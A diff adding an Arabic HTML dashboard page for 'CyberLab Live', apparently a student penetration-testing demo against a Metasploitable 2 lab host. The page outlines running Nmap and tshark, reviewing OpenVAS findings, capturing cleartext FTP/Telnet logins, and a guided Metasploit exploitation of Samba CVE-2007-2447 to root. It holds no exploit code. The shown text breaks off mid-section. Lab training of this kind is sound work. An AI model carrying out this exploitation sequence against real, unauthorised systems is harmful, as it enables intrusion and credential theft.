@@ -1,0 +1,664 @@
+<!DOCTYPE html>
+<html dir="rtl" lang="ar">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>CyberLab Live — منصة العرض الحيّة</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Crect width='24' height='24' rx='6' fill='%230b1222'/%3E%3Cpath d='M12 21s7-3.5 7-8.75V5.5L12 2.5 5 5.5v6.75C5 17.5 12 21 12 21z' fill='none' stroke='%2322d3ee' stroke-width='1.8'/%3E%3Cpath d='M9 12l2 2 4-4' fill='none' stroke='%2334d399' stroke-width='2'/%3E%3C/svg%3E">
+<link rel="stylesheet" href="/static/app.css">
+</head>
+<body>
+
+<svg style="display:none" xmlns="http://www.w3.org/2000/svg">
+  <symbol id="i-shield" viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="M9 12l2 2 4-4"/></symbol>
+  <symbol id="i-target" viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><circle cx="12" cy="12" r="5"/><circle cx="12" cy="12" r="1.5"/></symbol>
+  <symbol id="i-search" viewBox="0 0 24 24"><circle cx="11" cy="11" r="7"/><path d="M21 21l-4.3-4.3"/></symbol>
+  <symbol id="i-eye" viewBox="0 0 24 24"><path d="M2 12s3.5-7 10-7 10 7 10 7-3.5 7-10 7S2 12 2 12z"/><circle cx="12" cy="12" r="3"/></symbol>
+  <symbol id="i-bug" viewBox="0 0 24 24"><path d="M8 9a4 4 0 118 0v6a4 4 0 11-8 0z"/><path d="M8 12H3M21 12h-5M8 16l-4 2M20 18l-4-2M8 8L4 6M20 6l-4 2"/></symbol>
+  <symbol id="i-bolt" viewBox="0 0 24 24"><path d="M13 2L4 14h7l-1 8 9-12h-7z"/></symbol>
+  <symbol id="i-file" viewBox="0 0 24 24"><path d="M14 2H6a2 2 0 00-2 2v16a2 2 0 002 2h12a2 2 0 002-2V8z"/><path d="M14 2v6h6"/></symbol>
+  <symbol id="i-activity" viewBox="0 0 24 24"><path d="M22 12h-4l-3 9L9 3l-3 9H2"/></symbol>
+  <symbol id="i-server" viewBox="0 0 24 24"><rect x="3" y="4" width="18" height="7" rx="2"/><rect x="3" y="13" width="18" height="7" rx="2"/><path d="M7 7.5h.01M7 16.5h.01"/></symbol>
+  <symbol id="i-network" viewBox="0 0 24 24"><circle cx="12" cy="5" r="2.5"/><circle cx="5" cy="19" r="2.5"/><circle cx="19" cy="19" r="2.5"/><path d="M12 7.5v5M12 12.5L6 17M12 12.5l6 4.5"/></symbol>
+  <symbol id="i-play" viewBox="0 0 24 24"><path d="M6 4l14 8-14 8z"/></symbol>
+  <symbol id="i-stop" viewBox="0 0 24 24"><rect x="5" y="5" width="14" height="14" rx="2"/></symbol>
+  <symbol id="i-refresh" viewBox="0 0 24 24"><path d="M21 12a9 9 0 11-2.6-6.4"/><path d="M21 3v6h-6"/></symbol>
+  <symbol id="i-download" viewBox="0 0 24 24"><path d="M21 15v4a2 2 0 01-2 2H5a2 2 0 01-2-2v-4M7 10l5 5 5-5M12 15V3"/></symbol>
+  <symbol id="i-terminal" viewBox="0 0 24 24"><path d="M4 17l6-5-6-5"/><path d="M12 19h8"/></symbol>
+  <symbol id="i-alert" viewBox="0 0 24 24"><path d="M12 2L1 21h22z"/><path d="M12 9v5M12 17h.01"/></symbol>
+  <symbol id="i-check" viewBox="0 0 24 24"><path d="M20 6L9 17l-5-5"/></symbol>
+  <symbol id="i-clock" viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></symbol>
+  <symbol id="i-lock" viewBox="0 0 24 24"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V7a4 4 0 118 0v4"/></symbol>
+  <symbol id="i-database" viewBox="0 0 24 24"><ellipse cx="12" cy="5" rx="9" ry="3"/><path d="M3 5v14c0 1.7 4 3 9 3s9-1.3 9-3V5"/><path d="M3 12c0 1.7 4 3 9 3s9-1.3 9-3"/></symbol>
+  <symbol id="i-external" viewBox="0 0 24 24"><path d="M18 13v6a2 2 0 01-2 2H5a2 2 0 01-2-2V8a2 2 0 012-2h6"/><path d="M15 3h6v6M10 14L21 3"/></symbol>
+  <symbol id="i-flag" viewBox="0 0 24 24"><path d="M4 15s1-1 4-1 5 2 8 2 4-1 4-1V3s-1 1-4 1-5-2-8-2-4 1-4 1z"/><path d="M4 22v-7"/></symbol>
+  <symbol id="i-wifi" viewBox="0 0 24 24"><path d="M5 12.5a10 10 0 0114 0M8.5 16a5 5 0 017 0M12 19.5h.01M2 9a15 15 0 0120 0"/></symbol>
+  <symbol id="i-book" viewBox="0 0 24 24"><path d="M4 19.5A2.5 2.5 0 016.5 17H20V2H6.5A2.5 2.5 0 004 4.5z"/><path d="M4 19.5A2.5 2.5 0 006.5 22H20v-5"/></symbol>
+  <symbol id="i-key" viewBox="0 0 24 24"><circle cx="7.5" cy="15.5" r="4"/><path d="M10.5 12.5L21 2M16 7l3 3M19 4l3 3"/></symbol>
+</svg>
+
+<aside class="sidebar">
+  <div class="brand">
+    <div class="logo"><svg viewBox="0 0 24 24" fill="none" stroke="#031018" stroke-width="2"><use href="#i-shield"/></svg></div>
+    <div>
+      <b>CyberLab <span>Live</span></b>
+      <small>منصة العرض الحيّة</small>
+    </div>
+  </div>
+
+  <div class="case-box">
+    <span class="case-box-label">الحالة المكلّف بها</span>
+    <span class="case-box-en" dir="ltr">Case 1 — Legacy File Server · FTP · SMB/Samba · Telnet</span>
+  </div>
+
+  <nav class="nav" id="mainNav">
+    <button class="nav-item active" data-tab="overview">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><use href="#i-target"/></svg>
+      <span>نظرة عامة</span>
+    </button>
+    <button class="nav-item" data-tab="nmap">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><use href="#i-search"/></svg>
+      <span>Nmap</span>
+      <em class="nav-tag">01</em>
+    </button>
+    <button class="nav-item" data-tab="wireshark">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><use href="#i-eye"/></svg>
+      <span>Wireshark</span>
+      <em class="nav-tag">02</em>
+    </button>
+    <button class="nav-item" data-tab="openvas">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><use href="#i-bug"/></svg>
+      <span>OpenVAS</span>
+      <em class="nav-tag">03</em>
+    </button>
+    <button class="nav-item" data-tab="metasploit">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><use href="#i-bolt"/></svg>
+      <span>Metasploit</span>
+      <em class="nav-tag">04</em>
+    </button>
+    <button class="nav-item" data-tab="reports">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><use href="#i-file"/></svg>
+      <span>التقارير والمخرجات</span>
+    </button>
+  </nav>
+
+  <div class="sidebar-foot">
+    <div class="side-card">
+      <div class="side-card-title"><span class="dot" id="sideLiveDot"></span> المعمل الآن</div>
+      <div class="side-status" id="sideStatus">
+        <div><span>الهدف 172.28.0.10</span><b id="sideTarget">—</b></div>
+        <div><span>OpenVAS / GVM</span><b id="sideGvm">—</b></div>
+        <div><span>Metasploit</span><b id="sideMsf">—</b></div>
+        <div><span>التقاط الحزم</span><b id="sideCap">—</b></div>
+      </div>
+    </div>
+    <button class="ensure-btn" id="btnEnsure">
+      <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-refresh"/></svg>
+      تجهيز المعمل
+    </button>
+    <div class="side-note">كل الأرقام والنتائج تُقرأ لحظيًا من الأدوات الحقيقية.</div>
+  </div>
+</aside>
+
+<main class="main">
+  <header class="topbar">
+    <div class="topbar-title">
+      <span class="eyebrow">CyberLab Live · عرض حيّ</span>
+      <h2 id="pageTitle">نظرة عامة</h2>
+    </div>
+    <div class="topbar-case" dir="ltr">Case 1 — Legacy File Server · FTP · SMB/Samba · Telnet</div>
+    <div class="topbar-meta">
+      <span class="pill" id="clockPill"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-clock"/></svg><span id="clockText">--:--:--</span></span>
+      <span class="pill ok" id="topTargetPill"><span class="dot"></span>الهدف متصل</span>
+    </div>
+  </header>
+
+  <div class="content">
+
+    <!-- ================= OVERVIEW ================= -->
+    <section class="view active" id="view-overview">
+      <div class="hero-card">
+        <div class="hero-copy">
+          <div class="kicker"><span class="dot"></span> بيئة معملية معزولة · 172.28.0.0/24 · تشغيل حقيقي</div>
+          <h1>منصة العرض الحيّة<br><span class="grad">CyberLab Live</span></h1>
+          <p class="lead">
+            لوحة تحكّم تفاعلية تشغّل الأدوات الأمنية الحقيقية المستخدمة في المشروع —
+            <b>Nmap</b> و<b>Wireshark/tshark</b> و<b>OpenVAS/GVM</b> و<b>Metasploit</b> —
+            أمام المعيد مباشرة: أوامر تُنفَّذ، حزم تُلتقط، فحص يُدار عبر GMP، وجلسة root تُفتح فعليًا.
+          </p>
+          <div class="case-ribbon" dir="ltr">Case 1 — Legacy File Server · FTP · SMB/Samba · Telnet</div>
+          <div class="hero-actions">
+            <button class="btn primary" data-goto="nmap"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><use href="#i-search"/></svg>ابدأ العرض بـ Nmap</button>
+            <button class="btn ghost" data-goto="metasploit"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-bolt"/></svg>السيناريو الكامل Metasploit</button>
+            <button class="btn ghost" data-goto="reports"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-file"/></svg>التقارير</button>
+          </div>
+        </div>
+        <div class="hero-visual">
+          <div class="radar">
+            <div class="radar-ring r1"></div><div class="radar-ring r2"></div><div class="radar-ring r3"></div><div class="radar-ring r4"></div>
+            <div class="radar-cross"></div><div class="radar-sweep"></div>
+            <div class="radar-core"><b>172.28.0.10</b><span>Metasploitable 2</span></div>
+            <span class="radar-node n1" style="top:16%;left:72%"><i></i>FTP 21</span>
+            <span class="radar-node n2 red" style="top:48%;left:5%"><i></i>SMB 445</span>
+            <span class="radar-node n3" style="top:82%;left:63%"><i></i>Telnet 23</span>
+            <span class="radar-node n4" style="top:24%;left:6%"><i></i>HTTP 80</span>
+          </div>
+          <div class="float-chip fc1"><b>Nmap</b><span id="ovFcNmap">جاهز</span></div>
+          <div class="float-chip fc2"><b>tshark</b><span id="ovFcCap">جاهز</span></div>
+          <div class="float-chip fc3"><b>OpenVAS</b><span id="ovFcGvm">متصل</span></div>
+          <div class="float-chip fc4"><b>Metasploit</b><span id="ovFcMsf">—</span></div>
+        </div>
+      </div>
+
+      <div class="stat-grid" id="overviewStatus">
+        <div class="stat-card">
+          <div class="stat-ic cyan"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-server"/></svg></div>
+          <div class="stat-body">
+            <small>الهدف — Metasploitable 2</small>
+            <b id="ovTargetIp">172.28.0.10</b>
+            <span id="ovTargetPorts">جارٍ الفحص...</span>
+          </div>
+        </div>
+        <div class="stat-card">
+          <div class="stat-ic green"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-bug"/></svg></div>
+          <div class="stat-body">
+            <small>OpenVAS / GVM</small>
+            <b id="ovGvmTitle">—</b>
+            <span id="ovGvmSub">—</span>
+          </div>
+        </div>
+        <div class="stat-card">
+          <div class="stat-ic violet"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-bolt"/></svg></div>
+          <div class="stat-body">
+            <small>Metasploit Console</small>
+            <b id="ovMsfTitle">—</b>
+            <span id="ovMsfSub">—</span>
+          </div>
+        </div>
+        <div class="stat-card">
+          <div class="stat-ic amber"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-eye"/></svg></div>
+          <div class="stat-body">
+            <small>التقاط الحزم الحيّ</small>
+            <b id="ovCapTitle">—</b>
+            <span id="ovCapSub">—</span>
+          </div>
+        </div>
+      </div>
+
+      <div class="section-head">
+        <div><span class="phase-tag"><span class="num">00→04</span>Live Workflow</span><h2>مسار العرض الحيّ</h2></div>
+        <p>اضغط على أي بطاقة للانتقال إلى الأداة وتشغيلها مباشرة.</p>
+      </div>
+      <div class="tool-grid">
+        <button class="tool-card" data-goto="nmap">
+          <div class="tool-top"><span class="tool-num">01</span><div class="stat-ic cyan"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-search"/></svg></div></div>
+          <h3>Nmap — اكتشاف الشبكة</h3>
+          <p>6 فحوصات جاهزة + أمر مخصص، وبثّ مباشر للمخرجات مع استخراج المنافذ والخدمات.</p>
+          <div class="tool-foot"><span class="badge" id="toolNmapBadge">جاهز للتنفيذ</span><span class="go-arrow">فتح الأداة ←</span></div>
+        </button>
+        <button class="tool-card" data-goto="wireshark">
+          <div class="tool-top"><span class="tool-num">02</span><div class="stat-ic amber"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-eye"/></svg></div></div>
+          <h3>Wireshark — التقاط وتحليل</h3>
+          <p>التقاط حيّ على جسر labnet، مولّد حركة FTP/Telnet/HTTP حقيقي، تحليل البروتوكولات وfollow stream.</p>
+          <div class="tool-foot"><span class="badge" id="toolCapBadge">غير نشط</span><span class="go-arrow">فتح الأداة ←</span></div>
+        </button>
+        <button class="tool-card" data-goto="openvas">
+          <div class="tool-top"><span class="tool-num">03</span><div class="stat-ic green"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-bug"/></svg></div></div>
+          <h3>OpenVAS — اكتشاف الثغرات</h3>
+          <p>اتصال حيّ بـ GVM عبر GMP: حالة المهام، 160 نتيجة حقيقية، وبدء/إيقاف فحص جديد.</p>
+          <div class="tool-foot"><span class="badge" id="toolGvmBadge">—</span><span class="go-arrow">فتح الأداة ←</span></div>
+        </button>
+        <button class="tool-card" data-goto="metasploit">
+          <div class="tool-top"><span class="tool-num">04</span><div class="stat-ic violet"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-bolt"/></svg></div></div>
+          <h3>Metasploit — اختبار الاستغلال</h3>
+          <p>طرفية msfconsole حقيقية (PTY) مع سيناريو موجّه لاستغلال Samba CVE-2007-2447 والوصول إلى root.</p>
+          <div class="tool-foot"><span class="badge" id="toolMsfBadge">—</span><span class="go-arrow">فتح الأداة ←</span></div>
+        </button>
+      </div>
+
+      <div class="two-col overview-bottom">
+        <div class="panel">
+          <div class="panel-head"><h3><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-book"/></svg> خطة العرض المقترحة أمام المعيد</h3><span class="badge">~10 دقائق</span></div>
+          <ol class="guide-list">
+            <li><b>Nmap:</b> شغّل «إثبات الباب الخلفي vsftpd» (نتيجة فورية: <code>uid=0(root)</code>) ثم «خدمات Case 1 بالتفصيل» لإظهار 21/23/139/445.</li>
+            <li><b>Wireshark:</b> ابدأ الالتقاط ← أرسل جلسة FTP وجلسة Telnet وطلبات HTTP ← أوقف التحليل؛ تظهر بيانات الدخول بنص صريح.</li>
+            <li><b>OpenVAS:</b> اعرض 160 نتيجة حقيقية من التقرير المكتمل (11 Critical)، ثم ابدأ فحصًا حيًا وراقب حالته الفعلية في GVM.</li>
+            <li><b>Metasploit:</b> اضغط «تشغيل السيناريو الكامل» وراقب الطرفية حتى <code>uid=0(root)</code> ثم جرّب أوامر مثل <code>whoami</code> و<code>hostname</code>.</li>
+            <li><b>التقارير:</b> اختم بفتح التقرير النهائي وتقارير المراحل والعرض التقديمي.</li>
+          </ol>
+        </div>
+        <div class="panel">
+          <div class="panel-head"><h3><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-activity"/></svg> حالة المعمل اللحظية</h3><span class="badge" id="ovLabUpdated">—</span></div>
+          <div class="kv-list" id="ovLabDetails">
+            <div><span>المهاجم</span><b>172.28.0.1</b></div>
+            <div><span>واجهة الجسر</span><b id="ovIface">—</b></div>
+            <div><span>حاوية الهدف</span><b id="ovDocker">—</b></div>
+            <div><span>خدمات GVM</span><b id="ovGvmServices">—</b></div>
+            <div><span>مهمة OpenVAS الأساسية</span><b id="ovPrimaryTask">—</b></div>
+            <div><span>آخر تحديث</span><b id="ovTime">—</b></div>
+          </div>
+          <div class="note-box">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-lock"/></svg>
+            <div><b>التزام كامل بالأدلة الحقيقية</b><span>لا توجد نتائج مُحاكاة أو مُخزّنة مسبقًا في هذه المنصة؛ كل مخرجات الأدوات تُنفَّذ على هدف المعمل 172.28.0.10 داخل شبكة معزولة ومصرّح بها.</span></div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= NMAP ================= -->
+    <section class="view" id="view-nmap">
+      <div class="view-head">
+        <div>
+          <span class="phase-tag"><span class="num">01</span>Network Discovery</span>
+          <h1>Nmap — اكتشاف الشبكة والخدمات</h1>
+          <p>اختر فحصًا جاهزًا أو نفّذ أمر Nmap مخصصًا؛ المخرجات تُبثّ مباشرة أثناء تنفيذ الأداة الحقيقية.</p>
+        </div>
+        <div class="guard-badge"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-shield"/></svg><div><b>نطاق محمي</b><span dir="ltr">172.28.0.0/24</span></div></div>
+      </div>
+
+      <div class="preset-grid" id="nmapPresets"></div>
+
+      <div class="panel">
+        <div class="panel-head">
+          <h3>أمر Nmap مخصص</h3>
+          <span class="hint">الحارس الأمني يسمح بعناوين 172.28.0.10 / 172.28.0.0/24 فقط</span>
+        </div>
+        <div class="cmd-row">
+          <span class="cmd-prompt">$ nmap</span>
+          <input id="nmapCustom" class="mono-input" dir="ltr" placeholder="-sV -p 21,22,23,25,80,139,445 172.28.0.10" autocomplete="off" spellcheck="false">
+          <button id="nmapRunCustom" class="btn primary"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><use href="#i-play"/></svg>تشغيل</button>
+        </div>
+        <div class="hint" id="nmapCustomHint">مثال: <code dir="ltr">-sS -sV -p 21,23,445 172.28.0.10</code> — إذا لم يُذكر عنوان يُستهدف 172.28.0.10 تلقائيًا.</div>
+      </div>
+
+      <div class="panel terminal-panel">
+        <div class="panel-head">
+          <div class="term-title"><span class="term-dots"><i></i><i></i><i></i></span><span id="nmapCmdLabel">nmap — مخرجات حيّة</span></div>
+          <div class="term-actions">
+            <span id="nmapState" class="badge idle">جاهز</span>
+            <button id="nmapStop" class="btn sm danger" disabled><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-stop"/></svg>إيقاف</button>
+            <a id="nmapDownload" class="btn sm ghost hidden" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-download"/></svg>ملف المخرجات</a>
+          </div>
+        </div>
+        <pre id="nmapTerminal" class="terminal"><span class="term-muted">اختر فحصًا جاهزًا من الأعلى أو اكتب أمرًا مخصصًا ثم اضغط تشغيل...\nستظهر مخرجات Nmap الحقيقية هنا لحظة بلحظة.</span></pre>
+        <div class="term-foot" id="nmapMeta">لم يبدأ أي فحص بعد.</div>
+      </div>
+
+      <div class="two-col">
+        <div class="panel">
+          <div class="panel-head"><h3>النتائج المستخرجة من المخرجات الحيّة</h3><span class="badge" id="nmapPortCount">0 منفذ</span></div>
+          <div id="nmapHosts" class="host-chips"></div>
+          <div class="table-wrap">
+            <table class="data-table">
+              <thead><tr><th>المنفذ</th><th>البروتوكول</th><th>الحالة</th><th>الخدمة</th><th>الإصدار / التفاصيل</th></tr></thead>
+              <tbody id="nmapPortsBody"><tr><td colspan="5" class="empty">ستظهر المنافذ المكتشفة هنا بعد انتهاء الفحص.</td></tr></tbody>
+            </table>
+          </div>
+        </div>
+        <div class="panel">
+          <div class="panel-head"><h3>سجل الفحوصات الحيّة</h3><button class="btn sm ghost" id="nmapHistRefresh"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-refresh"/></svg>تحديث</button></div>
+          <div id="nmapHistory" class="history-list"><div class="empty">لا يوجد سجل بعد.</div></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= WIRESHARK ================= -->
+    <section class="view" id="view-wireshark">
+      <div class="view-head">
+        <div>
+          <span class="phase-tag"><span class="num">02</span>Traffic Analysis</span>
+          <h1>Wireshark / tshark — التقاط وتحليل الحركة</h1>
+          <p>التقاط حيّ على جسر شبكة المعمل مع حفظ PCAP، تحليل البروتوكولات، واستخراج البيانات الصريحة من FTP وTelnet وHTTP.</p>
+        </div>
+        <div class="guard-badge"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-wifi"/></svg><div><b>واجهة الالتقاط</b><span id="capIfaceBadge">—</span></div></div>
+      </div>
+
+      <div class="grid-3">
+        <div class="panel capture-card">
+          <div class="panel-head">
+            <h3><span class="rec-dot" id="capRecDot"></span> الالتقاط الحيّ</h3>
+            <span id="capStatusBadge" class="badge idle">متوقف</span>
+          </div>
+          <div class="cap-metrics">
+            <div><small>الواجهة</small><b dir="ltr" id="capIface">—</b></div>
+            <div><small>المدة</small><b id="capElapsed">0.0 ث</b></div>
+            <div><small>الحزم</small><b id="capCount">0</b></div>
+          </div>
+          <div class="btn-row">
+            <button id="btnCapStart" class="btn primary"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-play"/></svg>ابدأ الالتقاط</button>
+            <button id="btnCapStop" class="btn danger" disabled><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-stop"/></svg>إيقاف وتحليل</button>
+          </div>
+          <button id="btnWiresharkGui" class="btn ghost full"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-eye"/></svg>فتح واجهة Wireshark الرسومية</button>
+          <div class="hint" id="capHint">التقاط tshark حقيقي على جسر labnet — يُحفظ ملف PCAP تلقائيًا عند الإيقاف.</div>
+        </div>
+
+        <div class="panel traffic-card">
+          <div class="panel-head"><h3>مولّد حركة حقيقي</h3><span class="badge">نص صريح</span></div>
+          <p class="panel-desc">يرسل اتصالات فعلية إلى الهدف 172.28.0.10 لتظهر الحزم أمام المعيد لحظيًا:</p>
+          <div class="traffic-grid">
+            <button class="traffic-btn ftp" data-traffic="ftp"><b>جلسة FTP</b><span>USER / PASS + LIST</span></button>
+            <button class="traffic-btn telnet" data-traffic="telnet"><b>جلسة Telnet</b><span>تسجيل دخول + أوامر</span></button>
+            <button class="traffic-btn http" data-traffic="http"><b>طلبات HTTP</b><span>GET / و /mutillidae/</span></button>
+            <button class="traffic-btn scan" data-traffic="scan"><b>فحص Nmap سريع</b><span>أعلى 20 منفذًا</span></button>
+          </div>
+          <div id="trafficLog" class="mini-log"><span class="term-muted">سجل مولّد الحركة...</span></div>
+        </div>
+
+        <div class="panel">
+          <div class="panel-head"><h3>ملفات الالتقاط</h3><button class="btn sm ghost" id="capHistRefresh"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-refresh"/></svg></button></div>
+          <div id="captureHistory" class="history-list"><div class="empty">جارٍ التحميل...</div></div>
+          <div class="hint">ملف المشروع الأصلي: <a href="/files/pcap/lab_traffic.pcap" target="_blank">lab_traffic.pcap</a> (299 حزمة).</div>
+        </div>
+      </div>
+
+      <div class="panel">
+        <div class="panel-head">
+          <h3><span class="live-indicator" id="liveInd"></span> الحزم المباشرة</h3>
+          <span class="badge" id="livePacketsMeta">0 حزمة</span>
+        </div>
+        <div class="table-wrap live-table-wrap">
+          <table class="data-table packets-table">
+            <thead><tr><th>#</th><th>الوقت (ث)</th><th>المصدر</th><th>الوجهة</th><th>البروتوكول</th><th>الطول</th><th>المعلومات</th></tr></thead>
+            <tbody id="livePacketsBody"><tr><td colspan="7" class="empty">ابدأ الالتقاط ثم ولّد حركة حقيقية لتظهر الحزم هنا لحظيًا.</td></tr></tbody>
+          </table>
+        </div>
+        <div class="hint" id="livePacketsNote"></div>
+      </div>
+
+      <div id="captureAnalysis" class="analysis-wrap hidden">
+        <div class="section-head compact">
+          <div><span class="phase-tag"><span class="num">تحليل</span>PCAP Analysis</span><h2>نتيجة تحليل ملف الالتقاط</h2></div>
+          <div class="analysis-actions"><span class="badge" id="capFileBadge">—</span><a id="capPcapDownload" class="btn sm ghost" target="_blank"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-download"/></svg>تنزيل PCAP</a></div>
+        </div>
+
+        <div class="stat-grid" id="capStats"></div>
+
+        <div class="two-col">
+          <div class="panel">
+            <div class="panel-head"><h3>توزيع البروتوكولات (Protocol Hierarchy)</h3><span class="hint">tshark -z io,phs</span></div>
+            <div id="capProtocols" class="bar-list"></div>
+          </div>
+          <div class="panel secrets-panel">
+            <div class="panel-head"><h3>استخراج البيانات الحسّاسة — نص صريح</h3><span class="badge danger">اكتشاف حقيقي</span></div>
+            <div id="capSecrets"></div>
+          </div>
+        </div>
+
+        <div class="two-col">
+          <div class="panel">
+            <div class="panel-head"><h3>محادثات TCP</h3><span class="hint">tshark -z conv,tcp</span></div>
+            <pre id="capConv" class="mini-pre"></pre>
+          </div>
+          <div class="panel">
+            <div class="panel-head"><h3>تتبّع Stream / فلتر Wireshark</h3><span class="hint">tshark -z follow / -Y</span></div>
+            <div class="inline-form">
+              <label for="followStream">TCP Stream</label>
+              <select id="followStream" class="select"></select>
+              <button id="btnFollow" class="btn sm primary">استخراج المحادثة</button>
+            </div>
+            <pre id="followOut" class="mini-pre follow-out">اختر رقم stream ثم اضغط «استخراج المحادثة».</pre>
+            <div class="inline-form filter-form">
+              <label for="filterInput">Display Filter</label>
+              <input id="filterInput" class="mono-input" dir="ltr" value="ftp.request.command" placeholder="ftp.request.command" spellcheck="false">
+              <button id="btnFilter" class="btn sm primary">تطبيق</button>
+            </div>
+            <div class="chip-row" id="filterChips">
+              <button class="mini-chip" data-filter="ftp.request.command">ftp.request.command</button>
+              <button class="mini-chip" data-filter="telnet">telnet</button>
+              <button class="mini-chip" data-filter="http.request">http.request</button>
+              <button class="mini-chip" data-filter="tcp.flags.syn == 1 && tcp.flags.ack == 0">SYN فقط</button>
+            </div>
+            <div class="hint" id="filterResultMeta">—</div>
+            <div class="table-wrap small-table">
+              <table class="data-table"><thead><tr><th>#</th><th>المصدر</th><th>الوجهة</th><th>البروتوكول</th><th>المعلومات</th></tr></thead><tbody id="filterBody"></tbody></table>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= OPENVAS ================= -->
+    <section class="view" id="view-openvas">
+      <div class="view-head">
+        <div>
+          <span class="phase-tag"><span class="num">03</span>Vulnerability Scanning</span>
+          <h1>OpenVAS / GVM — اكتشاف الثغرات</h1>
+          <p>قراءة حيّة لبيانات Greenbone عبر GMP من socket الخادم: حالة الخدمات، المهمة الأصلية، 160 نتيجة حقيقية، وفحص جديد يُدار فعليًا.</p>
+        </div>
+        <a class="btn ghost" href="https://127.0.0.1:9392" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-external"/></svg>واجهة GSA (9392)</a>
+      </div>
+
+      <div class="two-col">
+        <div class="panel">
+          <div class="panel-head"><h3>حالة خدمات GVM والاتصال</h3><span id="gvmOkBadge" class="badge idle">جارٍ الفحص...</span></div>
+          <div id="gvmServices" class="svc-grid"></div>
+          <div class="kv-list" id="gvmPrimaryInfo">
+            <div><span>المهمة الأساسية</span><b>—</b></div>
+            <div><span>الحالة</span><b>—</b></div>
+            <div><span>آخر تقرير</span><b>—</b></div>
+          </div>
+          <div class="note-box">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-database"/></svg>
+            <div><b>مصدر البيانات</b><span>استدعاء GMP حقيقي عبر <code dir="ltr">/run/gvmd/gvmd.sock</code> باستخدام <code dir="ltr">gvm-cli</code> — نفس المصدر الذي وثّق التقرير الأصلي.</span></div>
+          </div>
+        </div>
+
+        <div class="panel live-scan-card">
+          <div class="panel-head"><h3>فحص حيّ — CyberLab Live Scan</h3><span id="liveScanStatus" class="badge idle">لم يبدأ</span></div>
+          <p class="panel-desc">ينشئ/يعيد استخدام مهمة <b>CyberLab Live Scan</b> على نفس الهدف الحقيقي (Full and fast) عبر GMP، دون المساس بالمهمة الأصلية وتقريرها المكوّن من 160 نتيجة.</p>
+          <div class="scan-progress"><div class="scan-bar" id="liveScanBar"></div></div>
+          <div class="kv-list" id="liveScanInfo">
+            <div><span>المهمة</span><b>—</b></div>
+            <div><span>الحالة</span><b>—</b></div>
+            <div><span>التقدّم</span><b>—</b></div>
+            <div><span>عدد التقارير</span><b>—</b></div>
+          </div>
+          <div class="btn-row">
+            <button id="btnOvStart" class="btn primary"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-play"/></svg>بدء فحص OpenVAS حيّ</button>
+            <button id="btnOvStop" class="btn danger" disabled><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-stop"/></svg>إيقاف الفحص</button>
+            <button id="btnOvRefresh" class="btn ghost sm"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-refresh"/></svg>تحديث</button>
+          </div>
